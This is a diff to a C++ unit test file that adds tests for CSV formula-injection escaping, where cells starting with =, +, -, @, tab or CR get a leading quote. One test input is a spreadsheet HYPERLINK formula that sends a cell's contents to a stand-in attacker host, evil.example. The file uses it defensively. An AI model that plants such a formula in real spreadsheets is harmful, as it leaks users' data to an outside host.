@@ -1,5 +1,6 @@
 // ============================================================================================
-// csv_format_test.cpp — E17 1C.2 test 4: the CSV field rules of cryo/app/csv_format.hpp.
+// csv_format_test.cpp — E17 1C.2 test 4 and 1C.7 (X1): the CSV field rules of
+// cryo/app/csv_format.hpp.
 // ============================================================================================
 #include <limits>
 #include <string>
@@ -27,6 +28,35 @@ int main() {
   expectEq(csvField("a\rb"), "\"a\rb\"", "field: CR is quoted");
   expectEq(csvField("die \"A\", left"), "\"die \"\"A\"\", left\"", "field: comma and quote");
   expectEq(csvField("tab\there;semi"), "tab\there;semi", "field: tab and semicolon are plain");
+
+  // ---- E17 1C.7 (X1): a text cell that starts like a formula is written as text ----
+  expectEq(csvField("=1+1"), "'=1+1", "formula: = gets a leading quote");
+  expectEq(csvField("+cmd"), "'+cmd", "formula: + gets a leading quote");
+  expectEq(csvField("-5"), "'-5", "formula: a TEXT cell with a leading - gets a leading quote");
+  expectEq(csvField("@SUM(A1)"), "'@SUM(A1)", "formula: @ gets a leading quote");
+  expectEq(csvField("\tx"), "'\tx", "formula: a leading TAB gets a leading quote");
+  expectEq(csvField("\rx"), "\"'\rx\"", "formula: a leading CR gets a quote, then CR quotes");
+  expectEq(csvField("=HYPERLINK(\"http://evil.example/?\"&A1,\"click\")"),
+           "\"'=HYPERLINK(\"\"http://evil.example/?\"\"&A1,\"\"click\"\")\"",
+           "formula: the review's label is text, then RFC 4180 quoted");
+  expectEq(csvField("@SUM(1+1),\"q\"\nline2"), "\"'@SUM(1+1),\"\"q\"\"\nline2\"",
+           "formula: comma, quote and LF after a leading @");
+  expectEq(csvField("a=b"), "a=b", "formula: = not at the start is plain");
+  expectEq(csvField(" =x"), " =x", "formula: a leading space is not a formula start");
+  expectEq(csvField("'quoted"), "'quoted", "formula: a leading quote alone is unchanged");
+  expectEq(csvField("T_max_C"), "T_max_C", "formula: an ordinary header is unchanged");
+  // Numbers never pass through csvField: csvNumber and csvInt keep a leading minus sign.
+  expectEq(csvNumber(-273.15), "-273.14999999999998", "formula: a negative number is unchanged");
+  expectEq(csvInt(-7), "-7", "formula: a negative integer is unchanged");
+  // Stamp values: a piece after a comma that starts like a formula gets the same quote.
+  expectEq(writeStampLines({{"station", "b1/s1"}}, false), "# station: b1/s1\n",
+           "stamp: a plain value is unchanged");
+  expectEq(writeStampLines({{"station", "b,=X,+Y, -Z"}}, false), "# station: b,'=X,'+Y, -Z\n",
+           "stamp: a piece after a comma that starts like a formula is quoted");
+  expectEq(writeStampLines({{"station", "b,\"=X\""}}, false), "# station: b,'\"=X\"\n",
+           "stamp: a piece after a comma that starts with a double quote is quoted");
+  expectEq(writeStampLines({{"mesh", "-1"}}, false), "# mesh: -1\n",
+           "stamp: the start of a value follows '# key: ' and is unchanged");
 
   // ---- csvNumber: %.17g, non-finite is empty ----
   expectEq(csvNumber(0.1), "0.10000000000000001", "number: 0.1 is %.17g");
